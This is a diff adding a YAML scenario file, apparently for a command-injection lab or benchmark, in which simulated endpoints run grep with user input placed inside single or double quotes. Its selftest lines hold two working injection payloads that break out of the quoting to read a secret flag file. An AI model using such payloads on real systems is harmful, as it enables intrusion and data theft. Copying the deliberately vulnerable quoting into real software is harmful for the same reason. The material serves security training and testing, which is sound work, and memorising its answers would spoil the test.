@@ -1,0 +1,33 @@
+# yaml-language-server: $schema=https://cyphernova1337.github.io/Touchstone/schema/scenario-1.json
+format: 1
+
+id: cmdi/quoted
+track: cmdi
+title: "Input inside single and double quotes."
+description: >
+  Two product searches run grep with the query in quotes: single quotes
+  have to be closed first, double quotes still expand $( ). The stats page
+  quotes properly and can't be broken out of.
+seed: 40102
+world:
+  site: {name: Northgate Ops}
+  zones:
+    - name: ops.test
+      records:
+        - {name: ops, type: A, value: "@ops"}
+  resolvers:
+    - {name: honest, ip: 10.77.0.2}
+  hosts:
+    - name: ops
+      ip: 10.77.0.20
+      role: cmdi
+      hostname: ops.ops.test
+      endpoints:
+        - {path: "/grep", param: "q", value: "Tent", command: "grep -i '{}' /app/files/products.txt", show: "output"}
+        - {path: "/match", param: "q", value: "Tent", command: "grep -i \"{}\" /app/files/products.txt", show: "output"}
+        - {path: "/stats", param: "f", value: "report-2026.csv", command: "wc -l /app/files/{}", show: "output", safe: true}
+input:
+  domain: ops.test
+selftest:
+  - {url: "http://ops.ops.test/grep?q=x'%20/dev/null;cat%20/app/secret/flag;'", via: "ops", contains: "TS{"}
+  - {url: "http://ops.ops.test/match?q=%24(cat%20/app/secret/flag%20%3E%262)", via: "ops", contains: "TS{"}
